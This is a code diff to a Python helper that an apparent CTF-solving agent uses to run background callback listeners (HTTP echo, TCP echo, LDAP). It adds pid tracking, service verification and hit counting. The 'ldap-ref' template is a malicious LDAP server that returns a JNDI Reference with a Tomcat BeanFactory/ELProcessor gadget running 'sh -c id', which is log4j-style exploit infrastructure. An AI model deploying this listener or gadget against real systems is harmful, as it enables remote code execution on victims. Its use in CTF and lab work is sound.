@@ -42,12 +42,15 @@ import contextlib
 import json
 import os
 import shutil
+import signal
 import socket
 import subprocess
 import sys
 import time
 
 STATE_PATH = os.path.join(os.path.expanduser("~"), ".ctf-agent-bgserve.json")
+# prune 的默认兜底：空项目名时清理存活超过 6 小时的服务
+DEFAULT_EMPTY_PROJECT_MAX_AGE = 6 * 3600.0
 
 # 常用服务类型：名字 → 生成器的说明（实际实现见 _template）
 KINDS = {
@@ -70,15 +73,18 @@ def safe_name(name: str) -> str:
     return out[:48] or "svc"
 
 
-def safe_port(port) -> int:
+def safe_port(port, *, allow_zero: bool = False) -> int:
     """端口强制为 int 并落在合法区间。
 
     stop() 会把端口拼进 shell 命令，若状态文件被篡改成字符串则存在注入风险，
-    所以读取后必须重新校验类型。
+    所以读取后必须重新校验类型。`allow_zero=True` 用于 `start --port 0`
+    （由内核分配空闲端口，D-13）。
     """
     try:
         n = int(port)
     except (TypeError, ValueError):
+        return 0
+    if allow_zero and n == 0:
         return 0
     return n if 1 <= n <= 65535 else 0
 
@@ -128,13 +134,20 @@ def _save_state(st: dict) -> None:
         pass
 
 
-def _template(kind: str, port: int, logpath: str) -> str:
-    """生成服务脚本内容。每个都是自包含的单文件。"""
+def _template(kind: str, port: int, logpath: str, pidfile: str = "") -> str:
+    """生成服务脚本内容。每个都是自包含的单文件。
+
+    2026-12-16 D-13：监听成功后把 `{"pid", "port"}` 写进 `pidfile`。
+    - start 据此拿到**真正的子进程 pid**（stop 可直接 kill）；
+    - `--port 0` 时据此拿到内核分配的实际端口；
+    - 绑定失败（端口被占）时不写 pidfile，start 才能识别"没起来"。
+    """
     if kind == "http-echo":
         return f'''#!/usr/bin/env python3
-import json, sys
+import json, os, sys
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 LOG = {logpath!r}
+PIDFILE = {pidfile!r}
 class H(BaseHTTPRequestHandler):
     def _log(self, body=""):
         with open(LOG, "a") as f:
@@ -149,14 +162,25 @@ class H(BaseHTTPRequestHandler):
         self.end_headers()
         self.wfile.write(b)
     def do_GET(self):
+        # D-16：verify 探针不写日志（否则起完服务就看到"有回连"）
+        if self.path == "/__bgserve_verify__" or self.headers.get("X-Bgserve-Verify") == "1":
+            self._reply({{"ok": True, "hits": "verify", "verify": True}})
+            return
         self._log(); self._reply({{"ok": True, "hits": "logged"}})
     def do_POST(self):
         n = int(self.headers.get("Content-Length") or 0)
         body = self.rfile.read(n).decode("utf-8", "replace") if n else ""
+        if self.path == "/__bgserve_verify__" or self.headers.get("X-Bgserve-Verify") == "1":
+            self._reply({{"ok": True, "hits": "verify", "verify": True}})
+            return
         self._log(body)
         self._reply({{"ok": True}})
     def log_message(self, *a): pass
-ThreadingHTTPServer(("0.0.0.0", {port}), H).serve_forever()
+srv = ThreadingHTTPServer(("0.0.0.0", {port}), H)
+if PIDFILE:
+    with open(PIDFILE, "w", encoding="utf-8") as _pf:
+        json.dump({{"pid": os.getpid(), "port": int(srv.server_address[1])}}, _pf)
+srv.serve_forever()
 '''
 
     if kind == "ldap-ref":
@@ -168,10 +192,11 @@ ThreadingHTTPServer(("0.0.0.0", {port}), H).serve_forever()
 返回的 Reference 指向本地已有 gadget（Tomcat BeanFactory + ELProcessor），
 不需要远程加载 class —— 这是 JDK 8u191+ 关闭 trustURLCodebase 后的通用打法。
 """
-import socket, threading
+import json, os, socket, threading
 
 PORT = __PORT__
 LOG = "__LOG__"
+PIDFILE = "__PID__"
 EL = ("${''.getClass().forName('java.lang.Runtime').getRuntime()"
       ".exec('sh -c id')}")
 
@@ -210,21 +235,36 @@ def build_reply(msgid):
     return tlv(0x30, tlv(0x02, bytes([msgid])) + tlv(0x02, b"\\x02") + body)
 
 
+VERIFY_SENTINEL = b"bgserve-verify"
+
+
+def _bind_reply(msgid):
+    return tlv(0x30,
+               tlv(0x02, bytes([msgid]))
+               + tlv(0x61, tlv(0x0A, b"\\x00") + tlv(0x04, b"") + tlv(0x04, b"")))
+
+
 def handle(c):
     try:
         data = c.recv(8192)
-        with open(LOG, "a") as f:
-            f.write("conn bytes=%d head=%s\\n" % (len(data), data[:40].hex()))
+        # D-17：verify 探针必须用真实 LDAP 客户端绝不会发的哨兵。
+        # 之前把匿名 bind 当探针，恰好是 log4j/JNDI 的真实首包 → 真实回连被吞、hits=0。
+        if data == VERIFY_SENTINEL:
+            c.sendall(_bind_reply(1))
+            return
+        # D-19：连上就断（端口探活：nc -z / /dev/tcp / nmap）不算回连，不写日志
         if not data:
             return
+        with open(LOG, "a") as f:
+            f.write("conn bytes=%d head=%s\\n" % (len(data), data[:40].hex()))
         if len(data) > 5 and data[0] == 0x30:
             msgid = data[5]
-            bind = tlv(0x30,
-                       tlv(0x02, bytes([msgid]))
-                       + tlv(0x61, tlv(0x0A, b"\\x00") + tlv(0x04, b"") + tlv(0x04, b"")))
-            c.sendall(bind)
+            c.sendall(_bind_reply(msgid))
             data2 = c.recv(8192)
             if data2:
+                # 搜索请求也记一行：证据里能看到 agent 让受害者去查的 DN
+                with open(LOG, "a") as f:
+                    f.write("search bytes=%d head=%s\\n" % (len(data2), data2[:80].hex()))
                 msgid2 = data2[5] if len(data2) > 5 else 2
                 c.sendall(build_reply(msgid2))
     except Exception as e:
@@ -244,21 +284,31 @@ s = socket.socket()
 s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
 s.bind(("0.0.0.0", PORT))
 s.listen(16)
+if PIDFILE:
+    with open(PIDFILE, "w", encoding="utf-8") as _pf:
+        json.dump({"pid": os.getpid(), "port": int(s.getsockname()[1])}, _pf)
 with open(LOG, "a") as f:
-    f.write("listening %d\\n" % PORT)
+    f.write("listening %d\\n" % s.getsockname()[1])
 while True:
     c, _ = s.accept()
     threading.Thread(target=handle, args=(c,), daemon=True).start()
 '''
-        return tpl.replace("__PORT__", str(port)).replace("__LOG__", logpath)
+        return (tpl.replace("__PORT__", str(port)).replace("__LOG__", logpath)
+                .replace("__PID__", pidfile))
 
     # tcp-echo
     return f'''#!/usr/bin/env python3
-import socket, threading
-PORT={port}; LOG={logpath!r}
+import json, os, socket, threading
+PORT={port}; LOG={logpath!r}; PIDFILE={pidfile!r}
 def handle(c):
     try:
         d=c.recv(4096)
+        if d == b"bgserve-verify":
+            c.sendall(d)
+            return
+        # D-19：空连接（端口探活）不写日志
+        if not d:
+            return
         with open(LOG,"a") as f: f.write(f"conn {{len(d)}} {{d[:200]!r}}\\n")
         c.sendall(d)
     except Exception: pass
@@ -267,6 +317,9 @@ def handle(c):
         except Exception: pass
 s=socket.socket(); s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)
 s.bind(("0.0.0.0",PORT)); s.listen(16)
+if PIDFILE:
+    with open(PIDFILE, "w", encoding="utf-8") as _pf:
+        json.dump({{"pid": os.getpid(), "port": int(s.getsockname()[1])}}, _pf)
 while True:
     c,_=s.accept(); threading.Thread(target=handle,args=(c,),daemon=True).start()
 '''
@@ -321,26 +374,191 @@ def _double_fork(cmd: list[str], logpath: str) -> bool:
     return True
 
 
+def _read_pidfile(path: str) -> dict | None:
+    try:
+        with open(path, encoding="utf-8") as f:
+            data = json.load(f)
+        return data if isinstance(data, dict) else None
+    except Exception:
+        return None
+
+
+def _pid_alive(pid: int) -> bool:
+    try:
+        os.kill(int(pid), 0)
+        return True
+    except ProcessLookupError:
+        return False
+    except Exception:
+        return False
+
+
+def _kill_pid(pid: int, *, timeout: float = 2.0) -> bool:
+    """SIGTERM → 等待 → SIGKILL；进程杀不掉返回 False。"""
+    try:
+        pid = int(pid)
+    except (TypeError, ValueError):
+        return False
+    if pid <= 0:
+        return False
+    try:
+        os.kill(pid, signal.SIGTERM)
+        try:
+            os.killpg(pid, signal.SIGTERM)
+        except Exception:
+            pass
+    except ProcessLookupError:
+        return True
+    except Exception:
+        return False
+    deadline = time.monotonic() + timeout
+    while time.monotonic() < deadline:
+        if not _pid_alive(pid):
+            return True
+        time.sleep(0.05)
+    try:
+        os.kill(pid, signal.SIGKILL)
+        try:
+            os.killpg(pid, signal.SIGKILL)
+        except Exception:
+            pass
+    except ProcessLookupError:
+        return True
+    except Exception:
+        return False
+    deadline = time.monotonic() + timeout
+    while time.monotonic() < deadline:
+        if not _pid_alive(pid):
+            return True
+        time.sleep(0.05)
+    return False
+
+
+def _wait_port_closed(port: int, *, timeout: float = 2.0) -> bool:
+    """等端口关闭；返回 True 表示已关闭（或本来就没开）。"""
+    if not port:
+        return True
+    deadline = time.monotonic() + timeout
+    while time.monotonic() < deadline:
+        if not port_listening(port, timeout=0.3):
+            return True
+        time.sleep(0.05)
+    return not port_listening(port, timeout=0.3)
+
+
+def _verify_service(kind: str, port: int) -> tuple[bool, str]:
+    """校验端口后面的**响应是不是我们起的服务**（D-13）。
+
+    原来只判 `port_listening(port)` —— 任何监听器都算通过，端口被别人占着
+    也报 `ok:true`（"假成功"）。
+    """
+    try:
+        if kind == "http-echo":
+            import urllib.request
+            _req = urllib.request.Request(
+                f"http://127.0.0.1:{int(port)}/__bgserve_verify__",
+                headers={"X-Bgserve-Verify": "1"},
+            )
+            with urllib.request.urlopen(_req, timeout=4) as resp:
+                raw = resp.read(400)
+            obj = json.loads(raw.decode("utf-8", "replace") or "{}")
+            if isinstance(obj, dict) and obj.get("ok") is True and "hits" in obj:
+                return True, "本地端口已连通（响应属于本服务）"
+            return False, "端口被别的服务占用（响应体不是本服务）"
+        if kind == "tcp-echo":
+            with socket.create_connection(("127.0.0.1", int(port)), timeout=3) as s:
+                s.sendall(b"bgserve-verify")
+                got = s.recv(64)
+            if got == b"bgserve-verify":
+                return True, "本地端口已连通（回显一致）"
+            return False, "端口被别的服务占用（回显不一致）"
+        if kind == "ldap-ref":
+            with socket.create_connection(("127.0.0.1", int(port)), timeout=3) as s:
+                s.settimeout(2)
+                s.sendall(b"bgserve-verify")
+                got = s.recv(16)
+            if got[:1] == b"\x30":
+                return True, "本地端口已连通（LDAP 应答正确）"
+            return False, "端口被别的服务占用（LDAP 应答不符）"
+    except Exception as exc:  # noqa: BLE001
+        return False, f"端口未监听/响应异常（{type(exc).__name__}: {exc}）"
+    return False, "未知 kind"
+
+
+# D-17：不再把 LDAP 匿名 bind 的 hex 当噪音（那是真实 JNDI 首包）
+_NOISE_MARKERS = ("__bgserve_verify__", "bgserve-verify")
+
+
+def _is_hit_line(line: str) -> bool:
+    """是不是真正的回连行（排除 verify 探针/启动日志）。"""
+    s = str(line or "").strip()
+    if not s:
+        return False
+    if s.startswith("listening "):
+        return False
+    # D-19：空连接（`conn 0 b''` / `conn bytes=0 head=`）不算回连
+    if s.startswith("conn 0 ") or s.startswith("conn bytes=0 "):
+        return False
+    return not any(m in s for m in _NOISE_MARKERS)
+
+
+def hits(name: str) -> dict:
+    """数真正的回连（D-16）：verify 探针不算。"""
+    name = safe_name(name)
+    rec = _load_state().get(name)
+    if not rec:
+        return {"ok": False, "hits": 0, "reason": f"没有名为 {name} 的服务"}
+    log = str(rec.get("log") or "")
+    try:
+        with open(log, encoding="utf-8", errors="replace") as fh:
+            lines = fh.read().splitlines()
+    except Exception:
+        lines = []
+    real = [ln for ln in lines if _is_hit_line(ln)]
+    # D-17：search 行是证据（能看到被查的 DN），但不是一次新的回连
+    hit_count = sum(1 for ln in real if not ln.lstrip().startswith("search "))
+    return {"ok": True, "hits": hit_count, "lines": real[-20:],
+            "log": log, "port": rec.get("port")}
+
+
 def start(name: str, port: int, kind: str, *, workdir: str = "") -> dict:
-    """起一个常驻服务并自校验。"""
+    """起一个常驻服务并自校验（D-13：记录 pid、校验响应、支持 --port 0）。"""
     if kind not in KINDS:
         return {"ok": False, "reason": f"未知 kind={kind}，可选 {list(KINDS)}"}
     name = safe_name(name)
-    port = safe_port(port)
-    if not port:
-        return {"ok": False, "reason": "端口非法（需 1-65535）"}
+    raw_port = port
+    port = safe_port(port, allow_zero=True)
+    if raw_port not in (0, "0") and not port:
+        return {"ok": False, "reason": "端口非法（需 0-65535，0=内核分配）"}
 
     st_now = _load_state()
     if name in st_now and port_listening(st_now[name].get("port", 0)):
         return {"ok": True, "already": True, "port": st_now[name]["port"],
                 "note": "已有同名服务在听，未重复启动"}
+    if port and port_listening(port):
+        owner = next((nm for nm, r in st_now.items()
+                      if int(r.get("port") or 0) == port), None)
+        if owner:
+            return {"ok": False,
+                    "reason": f"端口 {port} 已被本工具的服务 {owner} 占用；先 stop 或换端口"}
+        return {"ok": False,
+                "reason": f"端口 {port} 已被外部进程占用；换端口（可 --port 0）"}
 
     wd = workdir or os.path.expanduser("~")
+    try:
+        os.makedirs(wd, exist_ok=True)
+    except OSError as exc:
+        return {"ok": False, "reason": f"workdir 不可用：{exc}"}
     script = os.path.join(wd, f"bgserve_{name}.py")
     logpath = os.path.join(wd, f"bgserve_{name}.log")
+    pidfile = os.path.join(wd, f"bgserve_{name}.pid")
     with open(script, "w", encoding="utf-8") as f:
-        f.write(_template(kind, port, logpath))
+        f.write(_template(kind, port, logpath, pidfile))
     os.chmod(script, 0o755)
+    try:
+        os.remove(pidfile)
+    except OSError:
+        pass
 
     py = sys.executable or "python3"
     cmd = [py, script]
@@ -351,52 +569,84 @@ def start(name: str, port: int, kind: str, *, workdir: str = "") -> dict:
         _double_fork(cmd, logpath)
         method = "double-fork"
 
-    # 自校验：必须真的在听，不能"以为起了"
-    ok = False
-    for _ in range(20):
-        time.sleep(0.25)
-        if port_listening(port):
-            ok = True
+    # 等就绪 pidfile（绑定成功才写）。最多 10s（原 5s，兼容 systemd 慢启动）。
+    info = None
+    deadline = time.monotonic() + 10.0
+    while time.monotonic() < deadline:
+        info = _read_pidfile(pidfile)
+        if info:
             break
-
-    with locked_state() as st:
-        st[name] = {"port": port, "kind": kind, "script": script,
-                    "log": logpath, "method": method, "pid": None,
-                    # 记录归属项目：本地多题并行时，停猎要能按项目清理，
-                    # 否则逃过 killpg 的监听器会残留并干扰下一题。
-                    "project": os.environ.get("CTF_AGENT_PROJECT_ID", ""),
-                    "started_at": time.time()}
-        _save_state(st)
+        time.sleep(0.1)
+    pid = int(info.get("pid") or 0) if info else 0
+    actual_port = int(info.get("port") or port or 0) if info else port
+    if not info or not actual_port:
+        return {
+            "ok": False, "port": port or 0, "kind": kind, "method": method,
+            "script": script, "log": logpath,
+            "verify": "启动失败：没等到就绪信息（端口可能被占；看 log）",
+        }
+    ok, verify = _verify_service(kind, actual_port)
+    # 端口活着但响应不对 → 可能是别人的服务；也检查 pid 是否我们起的
+    if ok and pid and not _pid_alive(pid):
+        ok, verify = False, "进程已退出（端口可能被别的进程接手）"
+    if ok:
+        with locked_state() as st:
+            st[name] = {"port": actual_port, "kind": kind, "script": script,
+                        "log": logpath, "method": method, "pid": pid,
+                        "project": os.environ.get("CTF_AGENT_PROJECT_ID", ""),
+                        "started_at": time.time()}
+            _save_state(st)
+    else:
+        # 失败不登记（避免 start 失败还留下假状态）；顺手清掉半启动的进程
+        if pid and _pid_alive(pid):
+            _kill_pid(pid)
     return {
-        "ok": ok, "port": port, "kind": kind, "method": method,
-        "script": script, "log": logpath,
-        "verify": "本地端口已连通" if ok else "端口未监听（看 log）",
+        "ok": ok, "port": actual_port, "pid": pid or None, "kind": kind,
+        "method": method, "script": script, "log": logpath,
+        "verify": verify,
     }
 
 
 def stop(name: str) -> dict:
+    """停服务：优先按 pid 杀 + 复检端口；只有真的停了才删状态（D-13）。
+
+    原实现：`st.pop` 先删记录，`systemctl`/`fuser` 都在 `except: pass` 里，
+    杀失败也 `return {"ok": True}` → 进程还活着、记录已失联。
+    """
     name = safe_name(name)
-    with locked_state() as st:
-        rec = st.pop(name, None)
-        _save_state(st)
+    st = _load_state()
+    rec = st.get(name)
     if not rec:
         return {"ok": False, "reason": f"没有名为 {name} 的服务"}
-    # 优先 systemd-run 的 unit（argv 传参，不经 shell）
+    port = safe_port(rec.get("port"))
+    pid = rec.get("pid")
+    killed = False
+    if pid:
+        killed = _kill_pid(pid)
+    # systemd-run 的 unit（argv 传参，不经 shell）
     try:
         subprocess.run(["systemctl", "--user", "stop", f"ctfagent-{name}"],
                        capture_output=True, timeout=15)
     except Exception:
         pass
-    # 兜底：按端口找进程。端口从状态文件读回，必须重新校验成 int，
-    # 再作为 argv 传给 fuser —— 不拼进 shell 字符串（防注入）。
-    port = safe_port(rec.get("port"))
-    if port:
+    still = not _wait_port_closed(port)
+    # fuser 只作最后手段（没有 pid 或 pid 没杀掉时）
+    if still and (not pid or not killed):
         try:
             subprocess.run(["fuser", "-k", f"{port}/tcp"],
                            capture_output=True, timeout=15)
         except Exception:
             pass
-    return {"ok": True, "stopped": name, "port": port}
+        still = not _wait_port_closed(port)
+    ok = not still
+    if ok:
+        # 复检通过才删记录（原来先 pop 导致杀失败后记录永久失联）
+        with locked_state() as st2:
+            st2.pop(name, None)
+            _save_state(st2)
+    return {"ok": ok, "stopped": name if ok else None, "port": port,
+            "port_free": ok, "pid": pid or None,
+            **({"reason": "端口仍在监听（进程没杀掉）"} if not ok else {})}
 
 
 def prune(*, project: str = "", max_age_sec: float = 0.0,
@@ -407,6 +657,9 @@ def prune(*, project: str = "", max_age_sec: float = 0.0,
     代价是**停猎时不会被自动杀掉**。本地模式下同机会跑多道题，
     残留的 8000/636 监听会干扰下一题，所以提供按项目/时长清理的入口。
     """
+    # D-16 低项：空项目名（CTF_AGENT_PROJECT_ID 未设）按存活时长兜底
+    if not project and max_age_sec <= 0:
+        max_age_sec = DEFAULT_EMPTY_PROJECT_MAX_AGE
     st = _load_state()
     now = time.time()
     victims = []
@@ -418,11 +671,16 @@ def prune(*, project: str = "", max_age_sec: float = 0.0,
         if hit_proj or hit_age:
             victims.append(nm)
     stopped = []
+    failed = []
     if not dry_run:
         for nm in victims:
-            stop(nm)
-            stopped.append(nm)
-    return {"ok": True, "matched": victims, "stopped": stopped,
+            r = stop(nm)
+            if r.get("ok"):
+                stopped.append(nm)
+            else:
+                failed.append({"name": nm, "reason": r.get("reason") or "stop failed"})
+    return {"ok": not failed, "matched": victims, "stopped": stopped,
+            "failed": failed,
             "dry_run": dry_run, "project": project, "max_age_sec": max_age_sec}
 
 
@@ -454,10 +712,12 @@ def _selftest() -> int:
     # 真实起一个 http-echo 并自校验
     import tempfile
     wd = tempfile.mkdtemp()
-    port = 19877
-    r = start("selftest", port, "http-echo", workdir=wd)
+    r = start("selftest", 0, "http-echo", workdir=wd)
     chk("start 成功且自校验通过", r.get("ok") is True)
+    port = int(r.get("port") or 0)
+    chk("--port 0 返回实际端口", port > 0)
     chk("端口确实在听", port_listening(port))
+    chk("记录了 pid", bool(r.get("pid")))
     if r.get("ok"):
         import urllib.request
         try:
@@ -467,8 +727,7 @@ def _selftest() -> int:
             chk(f"HTTP 探测失败: {e}", False)
         s2 = stop("selftest")
         chk("stop 返回 ok", s2.get("ok") is True)
-        time.sleep(0.5)
-        chk("stop 后端口关闭", not port_listening(port, timeout=0.5))
+        chk("stop 后端口关闭", not port_listening(port, timeout=1.0))
 
     # name/port 清洗（防注入/路径穿越）
     chk("safe_name 去掉路径分隔", "/" not in safe_name("../../etc/passwd"))
@@ -500,6 +759,9 @@ def main(argv: list[str]) -> int:
     p = sub.add_parser("check")
     p.add_argument("--name", required=True)
 
+    p = sub.add_parser("hits", help="数真正的回连（排除 verify 探针）")
+    p.add_argument("--name", required=True)
+
     sub.add_parser("list")
 
     pp = sub.add_parser("prune", help="清理残留服务（按项目或存活时长）")
@@ -517,6 +779,11 @@ def main(argv: list[str]) -> int:
     if args.cmd == "stop":
         print(json.dumps(stop(args.name), ensure_ascii=False, indent=2))
         return 0
+
+    if args.cmd == "hits":
+        r = hits(args.name)
+        print(json.dumps(r, ensure_ascii=False, indent=2))
+        return 0 if r.get("ok") else 3
 
     if args.cmd == "check":
         rec = _load_state().get(args.name)
